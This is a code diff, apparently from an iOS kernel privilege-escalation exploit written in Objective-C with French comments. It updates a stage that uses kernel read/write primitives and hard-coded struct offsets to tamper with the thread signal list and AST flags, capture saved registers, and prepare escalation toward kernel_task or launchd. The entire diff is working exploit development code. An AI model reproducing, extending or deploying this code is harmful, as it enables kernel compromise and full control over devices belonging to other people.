@@ -21,6 +21,23 @@
 #import <sys/ucontext.h>
 #import <dlfcn.h>
 
+// v178 : capture des 29 registres du cadre de signal, sans rien restaurer.
+static volatile uint64_t v178Regs[29];
+static volatile uint64_t v178SP, v178PC, v178MCtx, v178Neon;
+static volatile int v178Hits;
+
+static void v178SignalHandler(int signo, siginfo_t *info, void *ctx)
+{
+    ucontext_t *uc = (ucontext_t *)ctx;
+    v178Hits++;
+    uint64_t *ss = (uint64_t *)&uc->uc_mcontext->__ss;
+    for (int i = 0; i < 29; i++) v178Regs[i] = ss[i];
+    v178SP = ss[31];
+    v178PC = ss[32];
+    v178MCtx = (uint64_t)(uintptr_t)uc->uc_mcontext;
+    v178Neon = (uint64_t)(uintptr_t)&uc->uc_mcontext->__ns;
+}
+
 // v177 : capture des registres du cadre de signal, et restauration.
 static volatile uint64_t v177Regs[29];
 static volatile uint64_t v177SP, v177PC;
@@ -1832,7 +1849,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v177 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v178 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1908,149 +1925,103 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S15 (v177): quels registres le noyau conserve-t-il ? =====
+        // ===== S16 (v178): que met le noyau dans les registres du cadre ? =====
         //
-        // Le fork place le chemin dans x[6] et argv dans x[11], ce qui suggere
-        // que le noyau ecrase x0..x2 avec ses propres arguments.  On le mesure :
-        // on injecte sur un thread BLOQUE de notre proc, en ecrivant des
-        // marqueurs connus dans x[0], x[1], x[2], x[6] et x[11] de son etat
-        // sauvegarde, puis on lit ce que le handler recoit.
+        // v177 a crashé : le thread principal, bloqué dans son run loop, s'est
+        // réveillé pendant qu'on ecrivait des marqueurs dans ses registres
+        // sauvegardes.  Le fork fait la meme chose, mais sur un thread de daemon
+        // qui ne se reveille pas.
         //
-        // Etat sauvegarde (arm_saved_state64) : flavor 4 octets + reserved 4,
-        // donc x[0] a +0x08, x[6] a +0x38, x[11] a +0x60.
-        //
-        // Le handler RESTAURE les cinq registres dans le ucontext avant de
-        // rendre la main : sinon le thread reprendrait avec nos marqueurs.
-        //
-        // F2-B uniquement.  Les masques et l'AST sont restaures a la fin.
+        // La question « quels registres le noyau conserve-t-il » se repond
+        // autrement, sans toucher a aucun autre thread : on s'injecte le signal
+        // a NOUS-MEMES (mecanisme valide en v175) et le handler dumpe les 29
+        // registres du cadre.  Aucune ecriture dans les registres de qui que ce
+        // soit -- seulement notre uu_siglist et notre AST, comme en v175.
         {
             struct sigaction sa, oldSa;
             memset(&sa, 0, sizeof(sa));
-            sa.sa_sigaction = v177SignalHandler;
+            sa.sa_sigaction = v178SignalHandler;
             sa.sa_flags = SA_SIGINFO;
             sigemptyset(&sa.sa_mask);
             int saRc = sigaction(SIGUSR2, &sa, &oldSa);
 
-            v177Hits = 0;
-            for (int i = 0; i < 29; i++) v177Regs[i] = 0;
+            sigset_t unblockSet, oldSet;
+            sigemptyset(&unblockSet);
+            sigaddset(&unblockSet, SIGUSR2);
+            int unRc = sigprocmask(SIG_UNBLOCK, &unblockSet, &oldSet);
 
-            // 1) un thread bloque qui n'est pas le notre
-            uint64_t headAddr = p + 0x90;
-            uint64_t rawFirst = 0;
-            uint64_t targetThread = 0;
-            if (!safe(headAddr) ||
-                krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) !=
-                    KRWStatusOK) {
-                [self writeRunLog:@"S15 ABORT proc+0x90 illisible"];
-                goto b1b_done;
-            }
+            v178Hits = 0;
+            for (int i = 0; i < 29; i++) v178Regs[i] = 0;
+            v178SP = 0;
+            v178PC = 0;
+            v178MCtx = 0;
+            v178Neon = 0;
+
+            uint64_t myUthread = thread + 0x5d0;
+            uint64_t slAddr = myUthread + 0xf0;   // qword qui contient 0xf4
+            uint64_t slBase = 0;
+            int slRead = krw_kreadbuf(slAddr, &slBase, sizeof(slBase));
             b1bOps++;
-            uint64_t cur = dec39(rawFirst);
-            for (int i = 0; i < 6 && b1bOps < B1B_BUDGET - 22; i++) {
-                if (!safe(cur)) break;
-                uint64_t pair[2] = {0, 0};
-                if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
-                    KRWStatusOK) {
-                    b1bOps++;
-                    break;
-                }
-                b1bOps++;
-                uint64_t next = dec39(pair[0]);
-                uint64_t tbase = cur - 0x5d0;
-                long long delta = (long long)(cur - thread);
-                if (delta != 0x5d0 && !targetThread) {
-                    uint32_t st = 0;
-                    if (safe(tbase + 0x1f0) &&
-                        krw_kreadbuf(tbase + 0x1f0, &st, sizeof(st)) ==
-                            KRWStatusOK) {
-                        b1bOps++;
-                        if ((st & 0xff) == 0x1) targetThread = tbase;
-                    }
-                }
-                if (!next || targetThread) break;
-                cur = next;
-            }
-
-            // 2) son etat sauvegarde
-            uint64_t rawSaved = 0;
-            uint64_t saved = 0;
-            if (targetThread && safe(targetThread + 0x108) &&
-                krw_kreadbuf(targetThread + 0x108, &rawSaved,
-                             sizeof(rawSaved)) == KRWStatusOK) {
-                b1bOps++;
-                saved = dec39(rawSaved);
-            }
+            uint64_t slArmed = slBase | (0x40000000ULL << 32);
+            int slW = krw_kwrite64_f2b(slAddr, slArmed);
+            b1bOps++;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S15_PICK sigaction=%d thread=%#llx saved=%#llx "
-                @"canon=%d ops=%d",
-                saRc, targetThread, saved, safe(saved) ? 1 : 0, b1bOps]];
+                @"S16_SIGLIST read=%d base=%#llx armed=%#llx w=%d "
+                @"sigaction=%d unblock=%d ops=%d",
+                slRead, slBase, slArmed, slW, saRc, unRc, b1bOps]];
 
-            if (targetThread && safe(saved)) {
-                uint64_t myU = targetThread + 0x5d0;
-                const int slots[5] = {0, 1, 2, 6, 11};
-                const uint64_t offs[5] = {0x08, 0x10, 0x18, 0x38, 0x60};
-                uint64_t orig[5] = {0, 0, 0, 0, 0};
-                int okRead = 1;
-                for (int k = 0; k < 5; k++) {
-                    if (krw_kreadbuf(saved + offs[k], &orig[k],
-                                     sizeof(orig[k])) != KRWStatusOK) {
-                        okRead = 0;
-                    }
-                    b1bOps++;
-                }
-                for (int k = 0; k < 5; k++) v177Orig[k] = orig[k];
-                v177Slots[0] = 0; v177Slots[1] = 1; v177Slots[2] = 2;
-                v177Slots[3] = 6; v177Slots[4] = 11;
+            usleep(400000);
+            int hits1 = v178Hits;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S16_PHASE1 hits=%d ops=%d", hits1, b1bOps]];
 
-                for (int k = 0; k < 5; k++) {
-                    uint64_t marker = 0xA000000000000000ULL | (uint64_t)slots[k];
-                    krw_kwrite64_f2b(saved + offs[k], marker);
-                    b1bOps++;
-                }
-
-                uint64_t slBase = 0, smBase = 0, astBase = 0;
-                krw_kreadbuf(myU + 0xf0, &slBase, sizeof(slBase));
-                krw_kreadbuf(myU + 0xf8, &smBase, sizeof(smBase));
-                krw_kreadbuf(targetThread + 0x430, &astBase, sizeof(astBase));
-                b1bOps += 3;
-                krw_kwrite64_f2b(myU + 0xf0, slBase | (0x40000000ULL << 32));
-                krw_kwrite64_f2b(myU + 0xf8, smBase & ~(0x40000000ULL << 32));
-                krw_kwrite64_f2b(targetThread + 0x430,
-                                 astBase | (0x80ULL << 32));
-                b1bOps += 3;
-
+            uint64_t astAddr = thread + 0x430;    // qword qui contient 0x434
+            uint64_t astBase = 0, astArmed = 0;
+            int astRead = -1, astW = -1;
+            if (hits1 == 0) {
+                astRead = krw_kreadbuf(astAddr, &astBase, sizeof(astBase));
+                b1bOps++;
+                astArmed = astBase | (0x80ULL << 32);
+                astW = krw_kwrite64_f2b(astAddr, astArmed);
+                b1bOps++;
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S15_ARMED okRead=%d sl=%#llx sm=%#llx ast=%#llx ops=%d",
-                    okRead, slBase, smBase, astBase, b1bOps]];
-
-                usleep(700000);
-
+                    @"S16_AST read=%d base=%#llx armed=%#llx w=%d ops=%d",
+                    astRead, astBase, astArmed, astW, b1bOps]];
+                usleep(400000);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S15_HITS hits=%d sp=%#llx pc=%#llx",
-                    v177Hits, v177SP, v177PC]];
-                if (v177Hits > 0) {
-                    for (int i = 0; i < 29; i++) {
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S15_REG x[%d]=%#llx", i, v177Regs[i]]];
-                    }
-                }
-
-                // restauration des masques et de l'AST
-                krw_kwrite64_f2b(myU + 0xf8, smBase);
-                krw_kwrite64_f2b(targetThread + 0x430, astBase);
-                b1bOps += 2;
+                    @"S16_PHASE2 hits=%d ops=%d", v178Hits, b1bOps]];
             }
+
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S16_HITS hits=%d sp=%#llx pc=%#llx mctx=%#llx neon=%#llx",
+                v178Hits, v178SP, v178PC, v178MCtx, v178Neon]];
+            if (v178Hits > 0) {
+                for (int i = 0; i < 29; i++) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S16_REG x[%d]=%#llx", i, v178Regs[i]]];
+                }
+            }
+
+            if (slRead == KRWStatusOK) {
+                krw_kwrite64_f2b(slAddr, slBase);
+                b1bOps++;
+            }
+            if (astRead == KRWStatusOK) {
+                krw_kwrite64_f2b(astAddr, astBase);
+                b1bOps++;
+            }
+            sigprocmask(SIG_SETMASK, &oldSet, NULL);
             sigaction(SIGUSR2, &oldSa, NULL);
             [self writeRunLog:[NSString stringWithFormat:
-                @"S15_RESULT hits=%d ops=%d budget=%d",
-                v177Hits, b1bOps, B1B_BUDGET]];
+                @"S16_RESULT hits=%d ops=%d budget=%d",
+                v178Hits, b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v177: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v178: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
